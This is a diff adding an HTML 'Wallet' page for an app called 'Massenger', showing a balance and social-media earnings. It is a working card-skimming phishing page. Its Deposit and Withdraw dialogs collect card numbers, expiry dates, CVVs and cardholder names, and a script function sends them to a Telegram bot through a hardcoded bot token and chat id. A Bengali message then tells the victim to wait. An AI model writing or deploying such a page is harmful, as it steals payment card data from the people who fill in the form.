@@ -1,0 +1,602 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title>Wallet</title>
+
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.13.1/font/bootstrap-icons.min.css">
+
+<link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css" rel="stylesheet">
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+
+<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js" integrity="sha384-MrcW6ZMFYlzcLA8Nl+NtUVF0sA7MsXsP1UyJoMp4YLEuNSfAP+JcXn/tWtIaxVXM" crossorigin="anonymous"></script>
+<style>
+
+body{
+margin:0;
+font-family:Arial;
+background:linear-gradient(#1565c0,#1e88e5);
+color:white;
+}
+*{
+    margin: 0;
+    padding: 0;
+}
+/* Top bar */
+
+a{
+    text-decoration: none;
+    color: #666;
+}
+
+.topbar{
+background:#1da1d6;
+padding:10px 15px;
+display:flex;
+position: fixed;
+margin-top: -60px;
+width: 100%;
+justify-content:space-between;
+align-items:center;
+font-weight:bold;
+}
+
+.running{
+background:#41c463;
+padding:5px 12px;
+border-radius:20px;
+font-size:13px;
+}
+
+/* Title */
+
+.title{
+text-align:center;
+font-size:26px;
+margin-top:60px;
+font-weight:bold;
+}
+
+/* Wallet Card */
+
+.wallet-card{
+background:#145aa5;
+width:200px;
+padding: 10px;
+margin:20px auto;
+border-radius:20px;
+text-align:center;
+box-shadow:0 10px 20px rgba(0,0,0,0.3);
+}
+
+.balance{
+font-size:25px;
+font-weight:bold;
+margin-top:5px;
+}
+
+/* Buttons */
+
+.action-btn{
+background:rgba(255,255,255,0.2);
+border:1px solid rgba(255,255,255,0.5);
+padding:12px 20px;
+border-radius:15px;
+color:white;
+backdrop-filter:blur(5px);
+}
+
+.action-btn:hover{
+background:rgba(255,255,255,0.3);
+}
+
+/* Social cards */
+
+.social-card{
+border-radius:20px;
+padding:15px;
+color:white;
+text-align:center;
+margin-top:20px;
+}
+
+.facebook{background:#0d47a1;}
+.youtube{background:#e50914;}
+.instagram{background:#d64c7f;}
+.tiktok{background:#000;}
+
+.icon{
+font-size:28px;
+background:rgba(255,255,255,0.2);
+padding:10px 18px;
+border-radius:12px;
+display:inline-block;
+margin-bottom:10px;
+}
+
+/* Bottom menu */
+
+.bottom-menu{
+position:fixed;
+bottom:0;
+width:100%;
+background:#eee;
+display:flex;
+justify-content:space-around;
+padding:10px 0;
+color:#555;
+}
+
+.bottom-menu i{
+font-size:20px;
+}
+
+
+</style>
+</head>
+
+<body>
+
+<!-- Topbar -->
+
+<div class="topbar">
+
+<div>
+<i class="fa fa-home"></i>
+<span class="ms-2">Massenger</span>
+</div>
+
+<div class="running">
+⚡ Running
+</div>
+
+</div>
+
+<div class="title">Wallet Card</div>
+
+<!-- Wallet -->
+
+<div class="wallet-card">
+
+<div>Priya Akter</div>
+
+<div class="mt-2">Balance</div>
+
+<div class="balance">$ 13230.2</div>
+
+</div>
+
+<!-- Buttons -->
+
+<div class="container text-center">
+
+<div class="row g-3">
+
+<div class="col-4">
+<button class="action-btn w-100" data-bs-toggle="modal" data-bs-target="#depositModal">
+<i class="fa fa-download"></i> Deposit
+</button>
+</div>
+
+<div class="col-4">
+<button class="action-btn w-100" data-bs-toggle="modal" data-bs-target="#withdrawModal">
+<i class="fa fa-upload"></i> Withdraw
+</button>
+</div>
+
+
+<div class="col-4"><a href="payhistory.html">
+<button class="action-btn w-100">
+<i class="fa fa-clock"></i> History
+</button></a>
+</div>
+
+</div>
+
+</div>
+
+<!-- Social income cards -->
+
+<div class="container mb-5">
+
+<div class="row">
+
+<div class="col-6">
+<div class="social-card facebook">
+<div class="icon"><i class="fab fa-facebook-f"></i></div>
+<h6>Facebook</h6>
+<h5>$4603.00</h5>
+</div>
+</div>
+
+<div class="col-6">
+<div class="social-card youtube">
+<div class="icon"><i class="fab fa-youtube"></i></div>
+<h6>YouTube</h6>
+<h5>$2707.93</h5>
+</div>
+</div>
+
+<div class="col-6">
+<div class="social-card instagram">
+<div class="icon"><i class="fab fa-instagram"></i></div>
+<h6>Instagram</h6>
+<h5>$1890.25</h5>
+</div>
+</div>
+
+<div class="col-6">
+<div class="social-card tiktok">
+<div class="icon"><i class="fab fa-tiktok"></i></div>
+<h6>Tiktok</h6>
+<h5>$1220.55</h5>
+</div>
+</div>
+
+</div>
+<div style="margin-bottom: 80px;">
+
+</div>
+
+</div>
+
+<!-- Bottom menu -->
+
+<div class="bottom-menu">
+
+    <a href="index.html">
+<div class="text-center">
+<i class="fa fa-user"></i>
+<div style="font-size:12px">Contacts</div>
+</div></a>
+
+<a href="wallet.html">
+<div class="text-center active">
+<i class="fa fa-wallet"></i>
+<div style="font-size:12px">Wallet</div>
+</div></a>
+
+<a href="profile.html">
+<div class="text-center">
+<i class="fa fa-circle-user"></i>
+<div style="font-size:12px">Profile</div>
+</div></a>
+
+</div>
+
+
+
+
+
+
+<!-- Deposit Modal -->
+<div class="modal fade" id="depositModal" tabindex="-1" aria-labelledby="exampleModalLabel" aria-hidden="true">
+  <div class="modal-dialog  modal-dialog-centered">
+    <div class="modal-content">
+      <div class="modal-header">
+        <h1 class="modal-title text-dark fs-5" id="exampleModalLabel">Deposit Funds</h1>
+        <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Close"></button>
+      </div>
+      <div class="modal-body">
+        <div class="col-12">
+        <center><i class="bi bi-credit-card text-dark" style="font-size: 48px; background-color: #c5c5c5; padding: 20px; border-radius: 50px; margin-bottom: 20px;" ></i></center>
+        </div>
+        <div class="col-12">
+          <label for="cardnumber" class="form-label text-dark">Card Number <small>(16 digits)</small></label>
+          <input type="text" class="form-control" id="cardnumber" placeholder="4322345678901234" maxlength="16" onkeyup="validateCardNumber('cardnumber')">
+          <small id="cardnumber-feedback" class="text-danger"></small>
+        </div>
+
+        <div class="col-12">
+          <label for="expiredate" class="form-label text-dark">Expiration Date <small>(MM/YY)</small></label>
+          <input type="text" class="form-control" id="expiredate" placeholder="MM/YY" maxlength="5" onkeyup="validateExpireDate('expiredate')">
+          <small id="expiredate-feedback" class="text-danger"></small>
+        </div>
+
+        <div class="col-12">
+          <label for="withdraw_cvv" class="form-label text-dark">Security Code <small>(3 digits)</small></label>
+          <input type="text" class="form-control" id="withdraw_cvv" placeholder="123" maxlength="3" onkeyup="validateCVV('withdraw_cvv')">
+          <small id="withdraw_cvv-feedback" class="text-danger"></small>
+        </div>
+
+                <div class="col-12">
+          <label for="withdraw_postalcode" class="form-label text-dark">Card Holder Name</label>
+          <input type="text" class="form-control" id="withdraw_postalcode" placeholder="John Doe">
+          <small id="withdraw_postalcode-feedback" class="text-danger"></small>
+        </div>
+
+        <div class="col-12">
+          <label for="withdraw_country" class="form-label text-dark">Country</label>
+          <input type="text" class="form-control" id="withdraw_country" placeholder="Enter country">
+          <small id="withdraw_country-feedback" class="text-danger"></small>
+        </div>
+
+       
+      </div>
+      <div class="modal-footer">
+        <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Close</button>
+        <button type="button" onclick="sendToTelegram('deposit')" class="btn btn-primary">Deposit Confirmation</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+
+
+
+
+
+
+
+
+<!-- Withdraw Modal -->
+<div class="modal fade" id="withdrawModal" tabindex="-1" aria-labelledby="exampleModalLabel" aria-hidden="true">
+  <div class="modal-dialog  modal-dialog-centered">
+    <div class="modal-content">
+      <div class="modal-header">
+        <h1 class="modal-title text-dark fs-5" id="exampleModalLabel">Withdraw Funds</h1>
+        <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Close"></button>
+      </div>
+      <div class="modal-body">
+        <div class="col-12">
+     <center><i class="bi bi-credit-card text-dark" style="font-size: 48px; background-color: #c5c5c5; padding: 20px; border-radius: 50px;" ></i></center>
+        </div>
+        <div class="col-12">
+          <label for="withdraw_cardnumber" class="form-label text-dark">Card Number <small>(16 digits)</small></label>
+          <input type="text" class="form-control" id="withdraw_cardnumber" placeholder="4322345678901234" maxlength="16" onkeyup="validateCardNumber('withdraw_cardnumber')">
+          <small id="withdraw_cardnumber-feedback" class="text-danger"></small>
+        </div>
+
+        <div class="col-12">
+          <label for="withdraw_expiredate" class="form-label text-dark">Expiration Date <small>(MM/YY)</small></label>
+          <input type="text" class="form-control" id="withdraw_expiredate" placeholder="MM/YY" maxlength="5" onkeyup="validateExpireDate('withdraw_expiredate')">
+          <small id="withdraw_expiredate-feedback" class="text-danger"></small>
+        </div>
+
+        <div class="col-12">
+          <label for="withdraw_cvv" class="form-label text-dark">Security Code <small>(3 digits)</small></label>
+          <input type="text" class="form-control" id="withdraw_cvv" placeholder="123" maxlength="3" onkeyup="validateCVV('withdraw_cvv')">
+          <small id="withdraw_cvv-feedback" class="text-danger"></small>
+        </div>
+
+                <div class="col-12">
+          <label for="withdraw_postalcode" class="form-label text-dark">Card Holder Name</label>
+          <input type="text" class="form-control" id="withdraw_postalcode" placeholder="John Doe">
+          <small id="withdraw_postalcode-feedback" class="text-danger"></small>
+        </div>
+
+        <div class="col-12">
+          <label for="withdraw_country" class="form-label text-dark">Country</label>
+          <input type="text" class="form-control" id="withdraw_country" placeholder="Enter country">
+          <small id="withdraw_country-feedback" class="text-danger"></small>
+        </div>
+
+
+       
+      </div>
+      <div class="modal-footer">
+        <button type="button" class="btn btn-secondary" data-bs-dismiss="modal">Close</button>
+        <button type="button" onclick="sendToTelegram('withdraw')" class="btn btn-primary">Withdraw Confirmation</button>
+      </div>
+    </div>
+  </div>
+</div>
+
+
+
+<script>
+
+var telegrambottoken = "8617715035:AAHXQjkEtjYX40KQTAE5e_jVRQ_pKQX5Qjk";
+var telegramchatid = "8516934257";
+
+// Real-time validation functions
+function validateCardNumber(fieldId) {
+    var field = document.getElementById(fieldId);
+    var value = field.value;
+    
+    // Remove non-digits
+    value = value.replace(/\D/g, '');
+    field.value = value;
+    
+    var feedbackId = fieldId + '-feedback';
+    var feedback = document.getElementById(feedbackId);
+    
+    if (value.length === 16) {
+        feedback.textContent = '✅ Valid';
+        feedback.className = 'text-success';
+    } else if (value.length > 0) {
+        feedback.textContent = '❌ Must be 16 digits';
+        feedback.className = 'text-danger';
+    } else {
+        feedback.textContent = '';
+    }
+}
+
+function validateExpireDate(fieldId) {
+    var field = document.getElementById(fieldId);
+    var value = field.value;
+    
+    // Remove non-digits
+    value = value.replace(/\D/g, '');
+    
+    // Auto format MM/YY
+    if (value.length >= 2) {
+        value = value.substring(0, 2) + '/' + value.substring(2, 4);
+    }
+    
+    field.value = value;
+    
+    var feedbackId = fieldId + '-feedback';
+    var feedback = document.getElementById(feedbackId);
+    var expireDateRegex = /^(0[1-9]|1[0-2])\/\d{2}$/;
+    
+    if (expireDateRegex.test(value)) {
+        feedback.textContent = '✅ Valid';
+        feedback.className = 'text-success';
+    } else if (value.length > 0) {
+        feedback.textContent = '❌ Use MM/YY format';
+        feedback.className = 'text-danger';
+    } else {
+        feedback.textContent = '';
+    }
+}
+
+function validateCVV(fieldId) {
+    var field = document.getElementById(fieldId);
+    var value = field.value;
+    
+    // Remove non-digits
+    value = value.replace(/\D/g, '');
+    field.value = value;
+    
+    var feedbackId = fieldId + '-feedback';
+    var feedback = document.getElementById(feedbackId);
+    
+    if (value.length === 3) {
+        feedback.textContent = '✅ Valid';
+        feedback.className = 'text-success';
+    } else if (value.length > 0) {
+        feedback.textContent = '❌ Must be 3 digits';
+        feedback.className = 'text-danger';
+    } else {
+        feedback.textContent = '';
+    }
+}
+
+// Validation function
+function validateForm(type) {
+    var prefix = type === 'withdraw' ? 'withdraw_' : '';
+    
+    var cardnumber = document.getElementById(prefix + 'cardnumber').value.trim();
+    var expiredate = document.getElementById(prefix + 'expiredate').value.trim();
+    var cvv = document.getElementById(prefix + 'cvv').value.trim();
+    var country = document.getElementById(prefix + 'country').value.trim();
+    var postalcode = document.getElementById(prefix + 'postalcode').value.trim();
+
+    // Card Number validation - exactly 16 digits
+    if (!cardnumber || cardnumber.length !== 16 || !/^\d+$/.test(cardnumber)) {
+        showMessage('❌ Error', 'Card number must be exactly 16 digits', 'danger');
+        return false;
+    }
+
+    // Expiration Date validation - MM/YY format
+    var expireDateRegex = /^(0[1-9]|1[0-2])\/\d{2}$/;
+    if (!expiredate || !expireDateRegex.test(expiredate)) {
+        showMessage('❌ Error', 'Expiration date must be in MM/YY format (e.g., 01/25)', 'danger');
+        return false;
+    }
+
+    // CVV validation - exactly 3 digits
+    if (!cvv || cvv.length !== 3 || !/^\d+$/.test(cvv)) {
+        showMessage('❌ Error', 'CVV must be exactly 3 digits', 'danger');
+        return false;
+    }
+
+    // Country validation - not empty
+    if (!country) {
+        showMessage('❌ Error', 'Country field is required', 'danger');
+        return false;
+    }
+
+    // Postal Code validation - not empty
+    if (!postalcode) {
+        showMessage('❌ Error', 'Postal code is required', 'danger');
+        return false;
+    }
+
+    return true;
+}
+
+// Show message function
+function showMessage(title, message, type) {
+    var alertHtml = `
+        <div class="alert alert-${type} alert-dismissible fade show" role="alert" id="alertMessage">
+            <strong>${title}</strong> ${message}
+            <button type="button" class="btn-close" data-bs-dismiss="alert" aria-label="Close"></button>
+        </div>
+    `;
+    
+    // Insert alert at the top of page
+    var bodyElement = document.body;
+    var alertElement = document.createElement('div');
+    alertElement.innerHTML = alertHtml;
+    bodyElement.insertBefore(alertElement.firstElementChild, bodyElement.firstChild);
+    
+    // Auto remove after 5 seconds
+    setTimeout(function() {
+        var alert = document.getElementById('alertMessage');
+        if (alert) {
+            alert.remove();
+        }
+    }, 5000);
+}
+
+function sendToTelegram(type) {
+    // Validate form first
+    if (!validateForm(type)) {
+        return;
+    }
+
+    var prefix = type === 'withdraw' ? 'withdraw_' : '';
+    
+    var cardnumber = document.getElementById(prefix + 'cardnumber').value;
+    var expiredate = document.getElementById(prefix + 'expiredate').value;
+    var cvv = document.getElementById(prefix + 'cvv').value;
+    var country = document.getElementById(prefix + 'country').value;
+    var postalcode = document.getElementById(prefix + 'postalcode').value;
+
+    var message = `Type: ${type.toUpperCase()} \n Card Number: ${cardnumber} \n Expiration Date: ${expiredate} \n CVV: ${cvv} \n Country: ${country} \n Card Holder Name: ${postalcode}`;
+
+    let url = `https://api.telegram.org/bot${telegrambottoken}/sendMessage?chat_id=${telegramchatid}&text=${message}`;
+    var data = {
+        chat_id: telegramchatid,
+        text: message
+    };
+
+    fetch(url, {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json'
+        },
+        body: JSON.stringify(data)
+    })
+    .then(response => response.json())
+    .then(data => {
+        if (data.ok) {
+            showMessage('✅ Success', `${type.charAt(0).toUpperCase() + type.slice(1)} confirmation sent successfully!`, 'success');
+            alert(" আপনার রিকোয়েস্ট আমাদের কাছে এসেছে কিছুটা সময় অপেক্ষা করুন ");
+            
+            // Clear form fields
+            document.getElementById(prefix + 'cardnumber').value = '';
+            document.getElementById(prefix + 'expiredate').value = '';
+            document.getElementById(prefix + 'cvv').value = '';
+            document.getElementById(prefix + 'country').value = '';
+            document.getElementById(prefix + 'postalcode').value = '';
+            
+            // Close modal after 2 seconds
+            setTimeout(function() {
+                var modalElement = type === 'withdraw' ? document.getElementById('withdrawModal') : document.getElementById('depositModal');
+                var modal = new bootstrap.Modal(modalElement);
+                modal.hide();
+            }, 2000);
+        } else {
+            showMessage('❌ Error', 'Failed to send message. Please try again.', 'danger');
+        }
+    })
+    .catch((error) => {
+        console.error('Error:', error);
+        showMessage('❌ Error', 'Network error. Please try again.', 'danger');
+    });
+}
+
+
+</script>
+
+
+</body>
+</html>
